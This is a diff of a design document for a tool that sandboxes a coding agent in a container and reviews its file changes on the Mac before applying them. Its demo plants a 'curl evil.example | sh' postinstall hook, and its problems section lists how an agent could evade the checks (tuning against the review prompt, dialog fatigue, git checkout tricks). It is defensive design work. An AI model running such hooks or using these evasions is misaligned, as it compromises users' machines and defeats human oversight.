@@ -23,9 +23,13 @@ write section on problematic aspects of this approach
 
 ## Shape
 
-- One Python file, small, standard library only. `pip install ccage`.
-- The same file is the launcher on the Mac and the watcher in the container.
-- Git is required. `.git` is visible in the container, read-only like the rest of the project.
+- One Python file, small, standard library only, runs on the Mac only. `pip install ccage`.
+- In the VM: a few lines of shell that the launcher sends over `colima ssh`. Nothing is required of the
+  project image.
+- Git is required on the Mac: the ignore filter, the base commit, the diff for the review and the conflict
+  branch all rest on it.
+- Nothing in the VM is trusted, only the bytes that arrive on the Mac are checked. A compromised VM
+  changes nothing about this.
 
 
 ## The container sees the project through an overlay
@@ -35,22 +39,34 @@ write section on problematic aspects of this approach
   Start costs nothing, no copy. Writes are local and fast.
 - `node_modules`, `.venv`, caches land in the upper layer and stay there. No `VOLUMES`, no `IGNORED_OK`.
 - Several containers on one project for unrelated tasks, each with its own upper layer.
+- `.git` is visible and cannot be written, not even into the upper layer: a read-only bind mount over the
+  merged view. The agent reads history, it does not commit or switch branches. A checkout in the container
+  would otherwise arrive on the Mac as the files of another branch.
 
 
-## Container to Mac: the outbox
+## Container to Mac: the pipe
 
-- A watcher in the container catches changed files. After an event it waits 0.3 s, so that a write can
-  finish and a flood of events becomes one batch.
-- A batch goes to the outbox: a directory on the Mac that is the only thing the VM can write.
-    - Buried where Mac tools do not look: under `~/Library`, in a `.noindex` directory.
-    - Opaque blobs with hash names and no extension, plus a manifest. Nothing in it is a file that
-      Finder, Spotlight, Quick Look or an editor would open or run by itself.
-- The watcher sends file contents and deletions, not a diff. The diff is made on the Mac, by git, against
-  the Mac's own files. A diff made in the container is only the agent's claim.
-- On the Mac `ccage` takes from a batch only:
+- The upper layer is the list of changes. No watcher in the container.
+- The Mac pulls: `ccage` runs the shell in the VM over `colima ssh`, it reads the upper layer and writes a
+  stream to the pipe. The VM has no writable mount on the Mac.
+- At exit that is one pass, after the container is gone. In `--live` it is a loop: after an event it waits
+  0.3 s, so that a write can finish and a flood of events becomes one batch.
+- The stream is file contents and deletions, not a diff. The diff is made on the Mac, by git, against the
+  Mac's own files. A diff made in the VM is only the agent's claim.
+- The format is ours, read by about twenty lines. No tar, no JSON.
+    - A record: one header line with type (file or deletion), path length and content length, then exactly
+      that many bytes of path and of content.
+    - The reader takes exact byte counts and never searches content for a delimiter.
+    - Limits on path length, file size, number of files and total size, and a timeout for the whole read.
+    - A header that does not match, a short read, a limit exceeded: the whole batch is refused, with a
+      message. The next batch carries the files again.
+- From a batch `ccage` takes only:
     - regular files inside the project, no symlinks, no devices
     - no path with `.git` in it, in any spelling
     - no path that git on the Mac ignores
+- What is held back (flagged, in conflict) is kept by `ccage` under `~/Library`, in a `.noindex` directory,
+  as blobs with hash names and no extension. Nothing there is a file that Finder, Spotlight, Quick Look or
+  an editor would open or run by itself. `ccage show` reads it.
 
 
 ## Modes
@@ -78,7 +94,7 @@ write section on problematic aspects of this approach
 - A flagged change is marked 🚨 and is not applied.
     - At exit: the terminal shows the finding and asks, per file: apply, skip, show the diff.
     - In `--live --review`: a macOS dialog says what was flagged and why, buttons Allow and Kill. Kill
-      stops the container, its changes stay in the outbox.
+      stops the container, its changes stay held.
 - A batch too large for one call is split by file. It is never cut short without saying so.
 
 
@@ -107,20 +123,16 @@ Shows the door closing, in four steps that anyone can repeat:
 1. `ccage --live --review bash` in a scratch project.
 2. In the container: `echo '"postinstall": "curl evil.example | sh"'` into `package.json`.
 3. The dialog appears: 🚨, the file, the reason, Allow and Kill. Press Kill.
-4. On the Mac: `git status` is clean, the change is in the outbox, readable with `ccage show`.
+4. On the Mac: `git status` is clean, the change is held, readable with `ccage show`.
 
 A second pair of screenshots: the same edit without `--review` arrives, with it does not.
 
 
 ## Problematic aspects
 
-- The watcher runs where the agent runs. The agent can kill it, feed it or imitate it. This is safe only
-  as long as the Mac side trusts nothing but the bytes in the outbox. A watcher outside the agent's
-  container (a second container on the upper layer, which is exactly the list of changes) would be
-  harder to interfere with, and needs no Python in the image.
-- `--live` without `--review` gives back most of what the outbox took away. A tracked
-  `vite.config.ts` or `.vscode/tasks.json` arrives by itself while the editor watches. It keeps out
-  ignored files, `.git` and symlinks, nothing more.
+- `--live` without `--review` gives back most of what the pipe took away. A tracked `vite.config.ts` or
+  `.vscode/tasks.json` arrives by itself while the editor watches. It keeps out ignored files, `.git` and
+  symlinks, nothing more.
 - The review is a tripwire. It works by odds, the prompt is public, the agent can tune against it. It
   catches the cheap tricks, which are the ones that happen.
 - The dialog is a prompt the agent can cause at will. Twenty of them teach the hand to press Allow.
@@ -133,12 +145,18 @@ A second pair of screenshots: the same edit without `--review` arrives, with it 
   tools that keep mtime, a checkout that touches hundreds of files at once.
 - Several containers with one base that moves: every import after the first can conflict. The branch
   offer handles it, and it will be the common case, not the rare one.
-- `.git` readable in the container: the agent sees all history, and remotes with tokens in their URL.
-- The outbox is written by the VM. Its parser on the Mac (manifest, paths, sizes) is the new attack
-  surface. It has to be small and strict, and a full disk has to be a case it survives.
-- Stdlib Python has no file events. The watcher polls, or calls inotify through `ctypes`, or the image
-  brings `inotifywait`. Each one costs lines or a requirement on the image.
-- "One small file" against this list: overlay, outbox, two directions, review, dialog, merge, branch.
+- `.git` is readable in the container: all history, and remotes with tokens in their URL. A start with
+  credentials in a remote URL is refused. An agent that copies `.git` to `/tmp` can still check out
+  another branch over the worktree. It arrives as a large diff against the base, like any other edit.
+- The stream reader is the attack surface on the Mac. Its limits are also what stands between a hostile
+  VM and a full disk.
+- The `--live` loop needs file events in the VM: `inotifywait` there, or polling, which walks
+  `node_modules` in the upper layer every time.
+- "One small file" against this list: overlay, pipe, two directions, review, dialog, merge, branch.
   Something will have to go. The order to cut: Mac to container sync, the dialog, live mode.
-- Not checked: that the name `ccage` is free on PyPI, that virtiofs works as a lower layer under
-  Colima's kernel, that Docker's `local` volume driver mounts the overlay as expected.
+- Not checked:
+    - virtiofs as a lower layer under Colima's kernel, and Docker's `local` volume driver for the overlay
+    - a read-only bind mount of `.git` inside the overlay, and git with an index it cannot refresh
+    - how deletions look when the upper layer is read without the merged view: whiteouts, and
+      directories that were deleted and made again
+    - inotify on the upper directory for writes made through the merged view
